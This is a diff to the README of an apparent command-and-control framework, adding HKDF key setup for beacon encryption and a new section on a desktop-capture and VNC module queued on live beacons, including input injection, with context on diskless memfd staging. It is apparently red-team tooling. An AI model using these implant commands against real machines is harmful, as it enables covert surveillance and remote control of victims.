@@ -32,7 +32,11 @@ python3 -c "import secrets; print(secrets.token_hex(32))"
 ```
 
 Edit `config/config.json` and paste the result into
-`crypto.aes_key_hex`.
+`crypto.master_key_hex`. The C2 and the beacon derive separate
+encryption and HMAC keys from it with HKDF-SHA256. `crypto.aes_key_hex`
+is accepted as a legacy fallback but should not be used for new
+deployments. Set `crypto.hmac_enabled` to `true` to authenticate
+envelopes.
 
 ## 4. Start the C2
 
@@ -186,6 +190,32 @@ inside `config.json` is the secret worth rotating after an engagement.
 This is **diskless staging**, not invisibility: `memfd_create` +
 `execveat` leave no file behind, but `open`-less execution is still
 visible to eBPF-based EDRs watching `memfd` executions.
+
+Full endpoint and key-derivation detail: [docs/STAGING.md](docs/STAGING.md).
+
+## 12. Desktop capture and VNC
+
+Build and stage the desktop BOF, then queue it on a live beacon:
+
+```
+make bof-desktop_vnc
+cp build/bof/desktop_vnc.x64.o sessions/uploads/
+```
+
+```
+Client ID: linux
+Command:   bof:desktop_vnc snap
+Client ID: linux
+Command:   bof:desktop_vnc serve 5900 view
+Client ID: linux
+Command:   bof:desktop_vnc stop
+```
+
+`snap` streams one base64-compressed grayscale frame back through
+`BeaconOutput`. `serve` starts a detached read-only RFB 3.8 server that
+any VNC client can watch; `full` adds input injection in the lab. See
+[docs/DESKTOP_VNC.md](docs/DESKTOP_VNC.md) for modes, display selection
+and output limits.
 
 ## Troubleshooting
 
